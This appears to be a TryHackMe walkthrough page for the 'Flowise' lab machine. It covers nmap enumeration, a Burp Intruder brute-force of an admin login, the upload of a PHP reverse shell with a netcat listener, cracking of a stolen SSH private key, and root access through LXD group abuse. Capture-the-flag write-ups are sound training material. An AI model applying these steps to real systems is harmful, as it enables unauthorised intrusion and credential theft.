@@ -1,0 +1,562 @@
+<!doctype html>
+<html lang="en">
+<head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width,initial-scale=1" />
+    <title>TryHackMe Walkthrough — Flowise</title>
+
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/normalize/8.0.1/normalize.min.css">
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism.min.css" rel="stylesheet" />
+
+    <style>
+        :root {
+            --accent: #6c5ce7;
+            --muted: #6b7280;
+        }
+
+        body {
+            font-family: Inter, system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial;
+            line-height: 1.6;
+            color: #111;
+            margin: 0;
+            background: #f7f7fb;
+        }
+
+        /* Centered header with larger heading and slogan */
+        header {
+            background: linear-gradient(90deg, #fff 0%, #f3f4f8 100%);
+            border-bottom: 1px solid #e6e9ef;
+            padding: 40px 24px;
+            text-align: center;
+        }
+
+        header h1 {
+            font-size: 2rem; /* Increased from 1.4rem */
+            margin: 0 0 8px;
+            color: #111;
+        }
+
+        header p.lead {
+            color: var(--muted);
+            font-size: 1.1rem; /* Slightly larger slogan */
+            margin: 0;
+        }
+
+        .container {
+            max-width: 980px;
+            margin: 24px auto;
+            padding: 16px;
+        }
+
+        nav.toc {
+            background: #fff;
+            border: 1px solid #e6e9ef;
+            padding: 12px;
+            border-radius: 10px;
+            margin-bottom: 16px;
+        }
+
+        nav.toc ul {
+            list-style: none;
+            padding: 0;
+            margin: 0;
+        }
+
+        nav.toc a {
+            display: block;
+            padding: 6px 8px;
+            color: #1f2937;
+            text-decoration: none;
+            border-radius: 6px;
+        }
+
+        nav.toc a:hover {
+            background: #f3f4ff;
+            color: var(--accent);
+        }
+
+        .card {
+            background: #fff;
+            border: 1px solid #e6e9ef;
+            padding: 14px;
+            border-radius: 12px;
+            margin-bottom: 14px;
+        }
+
+        .commands pre {
+            margin: 0;
+            overflow: auto;
+        }
+
+        .screenshot {
+            max-width: 100%;
+            border-radius: 8px;
+            border: 1px solid #e6e9ef;
+            margin-top: 10px;
+        }
+
+        .meta {
+            display: flex;
+            gap: 12px;
+            flex-wrap: wrap;
+            margin-top: 8px;
+        }
+
+        .chip {
+            background: #f1f5f9;
+            padding: 6px 10px;
+            border-radius: 999px;
+            font-size: 0.85rem;
+            color: #374151;
+        }
+
+        footer {
+            padding: 14px;
+            text-align: center;
+            color: #6b7280;
+            font-size: 0.9rem;
+        }
+
+
+        details summary {
+            cursor: pointer;
+            font-weight: 600;
+        }
+    </style>
+</head>
+<body>
+    <header>
+        <div class="container">
+            <h1>TryHackMe Walkthrough — <span id="machineName">Flowise</span></h1>
+            <p class="lead">Author: <strong><a href="https://github.com/basilleldho" target="_blank" style="text-decoration:none; color:inherit;">Basil Eldhose</a></strong> • Difficulty: <strong>Medium</strong> • Date: <span id="date">17/11/2025</span></p>
+        </div>
+    </header>
+    <main class="container">
+        <nav class="toc card" aria-label="Table of contents">
+            <h2>Table of Contents</h2>
+            <ul>
+                <li><a href="#overview">1. Overview</a></li>
+                <li><a href="#enumeration">2. Enumeration</a></li>
+                <li><a href="#exploitation">3. Exploitation</a></li>
+                <li><a href="#priv-esc">4. Privilege Escalation</a></li>
+                <li><a href="#conclusion">5. Conclusion &amp; Key Takeaways</a></li>
+            </ul>
+        </nav>
+
+        <section id="overview" class="card">
+            <h2>Overview</h2>
+            <p>Hi! Welcome to this walkthrough on the Flowise box. In this set of tasks you’ll learn: Service enumeration, Web exploitation, Linux enumeration, and Privilege escalation.</p>
+        </section>
+
+        <section id="enumeration" class="card">
+            <h2>Enumeration</h2>
+            <details open>
+                <summary>Reconnaissance</summary>
+                <pre><code class="language-bash">nmap -A 10.10.37.13 --open -Pn -oN nmap_flowise.txt</code></pre>
+
+                <div>
+                    <p><strong>What it does</strong></p>
+                    <ul>
+                        <li><code>nmap</code> — Network scanner.</li>
+                        <li><code>-A</code> — Aggressive scan (OS detection, version detection, default scripts, traceroute).</li>
+                        <li><code>10.10.37.13</code> — Target IP.</li>
+                        <li><code>--open</code> — Show only open ports.</li>
+                        <li><code>-Pn</code> — Skip host discovery (treat host as up).</li>
+                        <li><code>-oN nmap_flowise.txt</code> — Save human-readable output to <code>nmap_flowise.txt</code>.</li>
+                    </ul>
+                </div>
+                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\1.png" alt="nmap scan output" class="screenshot"/>
+                <p>Key findings</p>
+                <ul>
+                    <li>22/tcp open — SSH (OpenSSH 9.6p1 on Ubuntu)</li>
+                    <li>80/tcp open — HTTP (Apache httpd 2.4.58)</li>
+                    <li>Found robots.txt with 2 disallowed entries and a possible <code>/admin.php</code> and <code>/SeCR37.txt</code> entry.</li>
+                </ul>
+                <p>Robots.txt contained two disallowed paths pointing to sensitive resources.</p>
+                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\2.png" alt="Attempt to access admin.php — access denied" class="screenshot"/>
+                <pre><code class="language-none">
+User-agent: *
+Disallow: /admin.php
+Disallow: /SeCR37.txt
+                </code></pre>
+
+                <p>Attempting to open <code>/admin.php</code> directly by IP returned an access-denied message (site requires proper hostname).</p>
+                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\3.png" alt="Attempt to access admin.php — access denied" class="screenshot"/>
+
+                <p class="small">I also retrieved <code>/SeCR37.txt</code> which contained a hostname hint:</p>
+                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\4.png" alt="SeCR37.txt contents showing ritecms.local" class="screenshot"/>
+
+
+                <p class="small">Conclusion: the webserver uses name-based virtual hosts and expects requests for <code>ritecms.local</code>. Browsing by raw IP routes to a default vhost which denies access.</p>
+
+                <p class="small"><strong>Reproduce / Quick Checks:</strong></p>
+                <pre><code class="language-bash"># 1) Quick curl check (shows access-denied when not using proper Host)
+curl -i http://10.10.37.13/
+
+# 2) Emulate Host header (test if the site responds for ritecms.local)
+curl -i -H "Host: ritecms.local" http://10.10.37.13/
+
+# 3) Permanent browser solution on Kali - add hosts entry
+echo "10.10.37.13  ritecms.local" | sudo tee -a /etc/hosts
+# then browse to: http://ritecms.local/
+
+# 4) Other permanent browser solution on Kali - add hosts entry
+sudo nano /etc/hosts, then add 10.10.37.13  ritecms.local, then save.
+# then browse to: http://ritecms.local/</code></pre>
+
+                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\5.png" alt="Browser view of the default page" class="screenshot"/>
+                <p>Browse to: http://ritecms.local/</p>
+                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\6.png" alt="Browser view of the ritecms.local page" class="screenshot"/>
+                <p>Revisit /admin.php — it may be accessible only when the correct Hostname is supplied.</p>
+                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\7.png" alt="The login page for admin.php" class="screenshot"/>
+            </details>
+        </section>
+
+        <section id="exploitation" class="card">
+            <h2>Exploitation</h2>
+            <details open>
+                <summary>Initial Access</summary>
+                <div>
+                    <p><strong>Access the Login Page</strong></p>
+                    <ul>
+                        <li>Navigate to admin.php in the web browser.</li>
+                        <li>The page displays a username and password login form.</li>
+                        <li>Enter admin as the username.</li>
+                        <li>Type any random value as the password.</li>
+                        <li>Click on the Login button while Burp Suite Professional is running to intercept the request.</li>
+                    </ul>
+                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\8.png" alt="Login form submission with Burp Suite interception" class="screenshot"/>
+                </div>
+
+                <div>
+                    <p><strong>Capture the Request in Burp Suite</strong></p>
+                    <ul>
+                        <li>In Burp’s Proxy tab, locate the captured login request.</li>
+                        <li>Right-click the request and choose Send to Intruder.</li>
+                    </ul>
+                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\9.png" alt="Burp Suite intercepting the login request" class="screenshot"/>
+                </div>
+
+                <div>
+                    <p><strong>Configure Burp Intruder Positions</strong></p>
+                    <ul>
+                        <li>Go to the Intruder tab.</li>
+                        <li>Click on the Clear button to remove any pre-selected fields.</li>
+                        <li>Select the value of the password parameter and click Add to mark it as the payload position.</li>
+                        <li>Verify that the Attack Type is set to Sniper (used for testing one parameter at a time).</li>
+                    </ul>
+                    <h2>About Burp Intruder</h2>
+                    <p>Burp Intruder is a tool for automating customized attacks against web applications. It enables you to configure attacks that send the same HTTP request over and over again, inserting different payloads into predefined positions each time.</p>
+                    <h2>Sniper Attack</h2>
+                    <ul>
+                        <li>This attack places each payload into the marked payload position in turn. It uses a single payload set.</li>
+                        <li>The total number of requests generated in the attack is the product of the number of positions and the number of payloads in the payload set.</li>
+                        <li>The Sniper attack is useful for fuzzing a number of request parameters individually for common vulnerabilities.</li>
+                    </ul>
+                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\10.png" alt="Burp Intruder Positions tab configuration" class="screenshot"/>
+                </div>
+
+                <div>
+                    <p><strong>Set Up the Payloads</strong></p>
+                    <ul>
+                        <li>Open the Payloads tab.</li>
+                        <li>Click Load and upload the desired wordlist file containing password guesses.</li>
+                        <li>Look at the lab hint: “Our community may be able to help; the admin has pinned several important resources that could assist you. <a href="http://t.me/hackfest2025">Telegram Community</a>” this may point to curated resources or wordlists relevant to the lab.</li>
+                    </ul>
+                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\11.png" alt="Burp Intruder Payloads tab configuration" class="screenshot"/>
+                </div>
+
+
+                <div>
+                    <p><strong>Start the Attack</strong></p>
+                    <ul>
+                        <li>Click on Start Attack to begin the brute-force process.</li>
+                        <li>Burp Intruder will automatically try each password from the list against the captured request.</li>
+                        <li>Once the attack completes, examine the response or status codes in the results table.</li>
+                        <li>Identify the request that produces a different response — this typically indicates a successful login.</li>
+                    </ul>
+                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\12.png" alt="Burp Intruder attack results showing a successful response" class="screenshot"/>
+                </div>
+
+                <div>
+                    <p><strong>Verify the Credentials</strong></p>
+                    <ul>
+                        <li>Use the discovered credentials to log in to the admin panel.</li>
+                    </ul>
+                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\13.png" alt="Successful login to the admin panel" class="screenshot"/>
+                </div>
+
+                <div>
+                    <p><strong>Exploit File Upload Vulnerability</strong></p>
+                    <ul>
+                        <li>After successful login, navigate to the site’s Admin area and locate the File Manager.</li>
+                    </ul>
+                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\14.png" alt="Admin dashboard showing File Manager link" class="screenshot"/>
+                </div>
+
+                <div>
+                    <ul>
+                        <li>The File Manager section has an Upload area.</li>
+                    </ul>
+                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\15.png" alt="File Manager interface" class="screenshot"/>
+                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\19.png" alt="File Manager Upload button" class="screenshot"/>
+                </div>
+
+                <div>
+                    <ul>
+                        <li>The application may be vulnerable to unsafe file uploads.</li>
+                        <li>Back on the attacker machine, we will prepare to upload a reverse shell. Copy the file from <code>/usr/share/webshells/php/php-reverse-shell.php</code> into the appropriate directory, or download it from <code>https://raw.githubusercontent.com/pentestmonkey/php-reverse-shell/refs/heads/master/php-reverse-shell.php</code>.</li>
+                    </ul>
+                    <pre><code class="language-bash">sudo cp /usr/share/webshells/php/php-reverse-shell.php ~kali/Flowise</code></pre>
+                    <pre><code class="language-bash">wget https://raw.githubusercontent.com/pentestmonkey/php-reverse-shell/refs/heads/master/php-reverse-shell.php -O ~kali/Flowise/php-reverse-shell.php</code></pre>
+                    <h2>File Upload Vulnerability</h2>
+                    <p>File upload vulnerabilities occur when a web server allows users to upload files to its filesystem without sufficiently validating their name, type, contents, or size. Failing to properly enforce restrictions can allow an attacker to upload arbitrary and potentially dangerous files, such as server-side script files that enable Remote Code Execution (RCE).</p>
+                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\16.png" alt="The php-reverse-shell file" class="screenshot"/>
+                </div>
+
+                <div>
+                    <ul>
+                        <li>Then, replace the listener IP placeholder &lt;ATTACKER_IP&gt; with the attacker's listener address and save the file.</li>
+                    </ul>
+                    <pre><code class="language-bash">sudo nano php-reverse-shell.php</code></pre>
+                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\17.png" alt="Editing the php-reverse-shell file with attacker's IP" class="screenshot"/>
+                </div>
+
+                <div>
+                    <ul>
+                        <li>After saving the file, a listener must be started in the attacker environment.</li>
+                    </ul>
+                    <pre><code class="language-bash">nc -lvnp 4444</code></pre>
+                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\18.png" alt="Netcat listener running on port 4444" class="screenshot"/>
+
+                    <h2>Netcat (nc)</h2>
+                    <p>Netcat is a versatile networking utility used for reading from and writing to network connections using TCP or UDP. It's often used for simple network testing and establishing shells.</p>
+                    <p>Netcat can operate in 2 modes:</p>
+                    <ul>
+                        <li>Client Mode: Initiates a connection to a listening service.</li>
+                        <li>Listener Mode: Waits for an incoming connection on a specific port.</li>
+                    </ul>
+                </div>
+
+                <p><strong>What the Netcat command does</strong></p>
+                <ul>
+                    <li><code>nc</code> — Launches Netcat.</li>
+                    <li><code>-l</code> — Puts Netcat in listening mode.</li>
+                    <li><code>-v</code> — Enables verbose mode, displaying additional connection details.</li>
+                    <li><code>-n</code> — Instructs Netcat not to perform DNS resolution.</li>
+                    <li><code>-p 4444</code> — Specifies the port number (4444) Netcat should listen on.</li>
+                </ul>
+                <div>
+                    <p>Return to the web application, click the upload button, and select the <code>php-reverse-shell.php</code> file. Once the upload is complete, locate the file in the interface and click on it to trigger execution.</p>
+                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\20.png" alt="Uploading the reverse shell" class="screenshot"/>
+                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\21.png" alt="Uploaded file visible in File Manager" class="screenshot"/>
+                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\22.png" alt="Clicking the reverse shell file" class="screenshot"/>
+                </div>
+
+                <div>
+                    <p>After clicking the file in the web application, a connection was established back to the attacker's system.</p>
+                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\23.png" alt="Successful reverse shell connection in Netcat" class="screenshot"/>
+                    <p>The shell was presented in a non-interactive state, so an upgrade to an interactive shell was required to improve usability and command execution. After executing the Python command, Press Ctrl + Z to suspend (background) the shell job and regain control of the local terminal.</p>
+                    <pre><code class="language-bash">python3 -c 'import pty; pty.spawn("/bin/bash")'</code></pre>
+                    <ul>
+                        <li><code>python3 -c</code> — Executes the following Python code directly.</li>
+                        <li><code>import pty; pty.spawn("/bin/bash")</code> — Imports the pseudo-terminal module and spawns an interactive Bash shell within it.</li>
+                    </ul>
+                    <p>This improves behavior such as command history, job control, and screen rendering.</p>
+                </div>
+
+                <div>
+                    <pre><code class="language-bash">stty raw -echo; fg</code></pre>
+                    <ul>
+                        <li><code>stty raw -echo</code> — Configures the local terminal to send keystrokes directly (raw mode) without local interpretation or echoing.</li>
+                        <li><code>fg</code> — Brings the suspended shell job back to the foreground.</li>
+                    </ul>
+                    <p>The combination ensures that the remote shell handles input correctly, behaving more like a real terminal.</p>
+                </div>
+
+
+                <div>
+                    <pre><code class="language-bash">export TERM=xterm</code></pre>
+                    <ul>
+                        <li><code>export TERM=xterm</code> — Sets the TERM environment variable. This informs terminal-based programs that the terminal type is xterm, enabling full features like:</li>
+                        <ul>
+                            <li>Cursor Movement</li>
+                            <li>Color Support</li>
+                            <li>Interactive full-screen programs (nano, vim, top, etc.)</li>
+                        </ul>
+                    </ul>
+                    <p>This improves compatibility with applications that rely on terminal capabilities.</p>
+                </div>
+
+                <div>
+                    <p>After obtaining an initial reverse shell, basic enumeration of the system and local users was performed. Inside the <code>/home</code> directory, two user accounts were identified: henry and noah. Access to henry’s home directory was not possible because the current shell is running as the www-data user, which has very limited privileges.</p>
+                    <p>To better understand the permission structure, the group memberships of the users were inspected:</p>
+                    <pre><code class="language-bash">groups www-data</code></pre>
+                    <pre><code class="language-bash">groups noah</code></pre>
+                    <pre><code class="language-bash">groups henry</code></pre>
+                    <p>Group membership analysis:</p>
+                    <ul>
+                        <li>www-data: member of `www-data` and `noah`.</li>
+                        <li>noah: member of `noah`, `sudo`, `users`, and `henry`.</li>
+                        <li>henry: member of `henry`, `adm`, `cdrom`, `sudo`, `dip`, `plugdev`, `lxd`, and `noah`.</li>
+                    </ul>
+                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\24.png" alt="Group memberships output" class="screenshot"/>
+                    <p>This group configuration provides an important insight:</p>
+                    <ul>
+                        <li>The www-data user is part of the noah group.</li>
+                        <li>While reviewing the contents accessible to the current session (as `www-data`), the home directory of the user noah was inspected.</li>
+                        <li>Within this directory, a hidden folder named .ssh was identified. This folder typically stores SSH-related authentication files.</li>
+                        <li>Examining the contents of .ssh, three files were found: `authorized_keys`, `id_rsa`, and `id_rsa.pub`.</li>
+                        <li>The presence of a readable private key file (`id_rsa`) is notable, as it indicates a potential misconfiguration of file permissions.</li>
+                    </ul>
+                </div>
+                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\25.png" alt="Viewing the contents of the id_rsa private key" class="screenshot"/>
+                <p>To analyze the key, its content was copied and transferred to the attacker environment, where it was saved to a new file named id_rsa.</p>
+                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\26.png" alt="Saving the key on the attacker machine" class="screenshot"/>
+
+                <p>Now, we convert the private key into a hash format using ssh2john and then crack the password with John the Ripper.</p>
+                <pre><code class="language-bash">ssh2john id_rsa > hash</code></pre>
+                <ul>
+                    <li><code>ssh2john</code> — A utility from John the Ripper (JtR) used to extract the password-derived hash from an encrypted SSH private key file.</li>
+                    <li><code>id_rsa</code> — The filename of the private key.</li>
+                    <li><code>> hash</code> — Redirects the output to a file named hash.</li>
+                </ul>
+                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\27.png" alt="Running ssh2john to extract the hash" class="screenshot"/>
+                <p>Then use John the Ripper to crack the generated hash file.</p>
+                <pre><code class="language-bash">john hash --wordlist=wordlist.txt</code></pre>
+                <ul>
+                    <li><code>john</code> — Invokes John the Ripper.</li>
+                    <li><code>hash</code> — The input file containing the extracted key hash.</li>
+                    <li><code>--wordlist=wordlist.txt</code> — Specifies the dictionary file to use for the brute-force attempt.</li>
+                </ul>
+
+                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\28.png" alt="John the Ripper cracking the hash" class="screenshot"/>
+                <p>After cracking, we discovered the private key's passphrase (which belongs to henry). We then used the private key along with the cracked password to log in via SSH as henry.</p>
+                <pre><code class="language-bash">chmod 600 id_rsa</code></pre>
+                <ul>
+                    <li><code>chmod 600</code> — Sets the file permissions to read and write for the owner only. This is required by the SSH client for private keys.</li>
+                    <li><code>id_rsa</code> — The private key file.</li>
+                </ul>
+                <pre><code class="language-bash">ssh henry@10.10.37.13 -i id_rsa</code></pre>
+                <ul>
+                    <li><code>ssh</code> — The Secure Shell client.</li>
+                    <li><code>henry@10.10.37.13</code> — Specifies the username (`henry`) and the target IP.</li>
+                    <li><code>-i id_rsa</code> — Specifies the private key file (`id_rsa`) to use for authentication.</li>
+                </ul>
+                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\29.png" alt="Changing permissions and SSH login command" class="screenshot"/>
+                <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\34.png" alt="Successful SSH login as henry" class="screenshot"/>
+            </details>
+        </section>
+
+        <section id="priv-esc" class="card">
+            <h2>Privilege Escalation</h2>
+            <details open>
+                <summary>LXD Group Exploitation</summary>
+                <div>
+                    <p>After successfully logging in, we are now operating as the user henry. Next, we begin checking for possible privilege-escalation paths. While reviewing Henry’s group memberships, we noticed an interesting one: `lxd`, which can potentially be used for escalating privileges.</p>
+                    <h2>About LXD</h2>
+                    <p>LXD is a system container and virtual machine manager built on top of LXC. It allows users to create and manage lightweight containers on a Linux system, similar to how Docker works but focused on system-level functionality.</p>
+                    <h2>Key Points About LXD</h2>
+                    <ul>
+                        <li>LXD containers behave like lightweight virtual machines.</li>
+                        <li>Users who belong to the `lxd` group can interact with the LXD daemon without needing root privileges.</li>
+                        <li>This group membership gives significant control, as container management can be abused to gain root access on the host.</li>
+                    </ul>
+                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\30.png" alt="Henry's group membership list showing lxd" class="screenshot"/>
+                </div>
+
+                <div>
+                    <p>We will use the lxd-alpine-builder repository on GitHub, a utility for creating Alpine Linux images compatible with LXD for exploitation purposes.</p>
+                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\31.png" alt="GitHub repository for lxd-alpine-builder" class="screenshot"/>
+                    <p>We proceed by cloning the repository on our attacker machine, allowing us to review and use the files locally.</p>
+                    <pre><code class="language-bash">git clone https://github.com/saghul/lxd-alpine-builder.git</code></pre>
+                    <p>Clones the remote Git repository.</p>
+                    <pre><code class="language-bash">cd lxd-alpine-builder</code></pre>
+                    <p>Changes the directory to the cloned project folder.</p>
+                    <pre><code class="language-bash">sudo ./build-alpine</code></pre>
+                    <ul>
+                        <li><code>sudo</code> — Runs the command with administrative (root) privileges (often required for container image building).</li>
+                        <li><code>./build-alpine</code> — Executes the Alpine image build script.</li>
+                    </ul>
+
+                    <div>
+                        <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\32.png" alt="Output of the build-alpine script" class="screenshot"/>
+                        <p>After the build script finishes generating the image, we remove any previously existing files to ensure a clean environment.</p>
+                        <p>Next, we start a simple Python-based web server in the current directory so that the generated image can be served over the network to the victim machine.</p>
+                        <pre><code class="language-bash">rm alpine-v3.13-x86_64-20210218_0139.tar.gz</code></pre>
+                        <pre><code class="language-bash">python3 -m http.server</code></pre>
+                        <ul>
+                            <li><code>python3 -m http.server</code> — Starts a basic HTTP server, serving files from the current directory on port 8000 (by default).</li>
+                        </ul>
+                        <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\33.png" alt="Python HTTP server running" class="screenshot"/>
+                        <p>Back in Henry’s SSH connection, we move to the <code>/tmp</code> directory and use wget to retrieve the image from the attacker machine.</p>
+                        <pre><code class="language-bash">cd /tmp</code></pre>
+                        <pre><code class="language-bash">wget http://10.9.252.175:8000/alpine-v3.22-x86_64-20251108_1059.tar.gz</code></pre>
+                        <ul>
+                            <li>This command downloads the LXD image from the attacker machine's IP address (`10.9.252.175`) on port 8000.</li>
+                        </ul>
+                        <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\35.png" alt="Wget downloading the LXD image on the victim machine" class="screenshot"/>
+                    </div>
+                </div>
+                <div>
+                    <p>After downloading the image, we import it into LXD, initialize a new container, configure it to mount the host's root filesystem, and then start it.</p>
+                    <pre><code class="language-bash">lxc image import alpine-v3.22-x86_64-20251108_1059.tar.gz --alias alpine</code></pre>
+                    <ul>
+                        <li>Imports the image into LXD and assigns it the alias alpine.</li>
+                    </ul>
+                    <pre><code class="language-bash">lxc init alpine ignite -c security.privileged=true</code></pre>
+                    <ul>
+                        <li>Creates a new container named ignite from the `alpine` image.</li>
+                        <li>The `security.privileged=true` flag sets the container to run in privileged mode.</li>
+                    </ul>
+                    <pre><code class="language-bash">lxc config device add ignite mydevice disk source=/ path=/mnt/root recursive=true</code></pre>
+                    <ul>
+                        <li>Adds a disk device to the container, mapping the host's root directory (`source=/`) into the container at the path `/mnt/root`.</li>
+                    </ul>
+                    <pre><code class="language-bash">lxc start ignite</code></pre>
+                    <ul>
+                        <li>Starts the newly configured container.</li>
+                    </ul>
+                    <pre><code class="language-bash">lxc exec ignite /bin/sh</code></pre>
+                    <ul>
+                        <li>Executes an interactive shell (`/bin/sh`) inside the running container.</li>
+                    </ul>
+                    <p>Once inside the container shell, we have access to the host's entire filesystem, which is mounted at `/mnt/root`.</p>
+                    <p>Inside this directory, we can browse the host machine’s actual filesystem, including the root user’s home directory.</p>
+                    <pre><code class="language-bash">cd /mnt/root/root</code></pre>
+                    <p>To get the root flag:</p>
+                    <pre><code class="language-bash">cat root_flag.txt</code></pre>
+
+                    <img src="C:\Users\BASIL\Pictures\Screenshots\Flowise\36.png" alt="Successful root access and finding the flag" class="screenshot"/>
+
+                </div>
+            </details>
+        </section>
+
+        <section id="conclusion" class="card">
+            <h2>Conclusion & Key Takeaways</h2>
+            <details open>
+                <summary>Summary of the Attack Path and Learned Skills</summary>
+                <div>
+                    <p>The Flowise machine provided an excellent, hands-on learning experience that chained together multiple cybersecurity disciplines.</p>
+                    <ul>
+                        <li><code>Initial Enumeration: </code>Discovery of an obscure hostname (`ritecms.local`) via hidden files (`/SeCR37.txt`), bypassing default virtual host restrictions.</li>
+                        <li><code>Exploitation: </code>A simple but effective Brute-Force Attack using Burp Suite cracked the web application's admin credentials.</li>
+                        <li><code>Initial Access: </code>A classic Unsafe File Upload vulnerability was exploited to gain a reverse shell as the low-privileged `www-data` user.</li>
+                        <li><code>Lateral Movement (User): </code>A critical System Misconfiguration was found where the `id_rsa` private key for user `henry` was readable by the `www-data` group (due to an indirect group membership). This key was successfully cracked and used to pivot to the `henry` user via SSH.</li>
+                        <li><code>Privilege Escalation (Root): </code>The final step leveraged `henry`'s membership in the `lxd` group to perform an LXD Container Escape. By mounting the host's root filesystem into a custom container, root privileges were obtained.</li>
+                    </ul>
+                </div>
+            </details>
+        </section>
+
+
+    </main>
+    <footer>
+        Made with&#x2764; by WhiteBug Information Security.
+    </footer>
+
+
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js"></script>
+</body>
+</html>
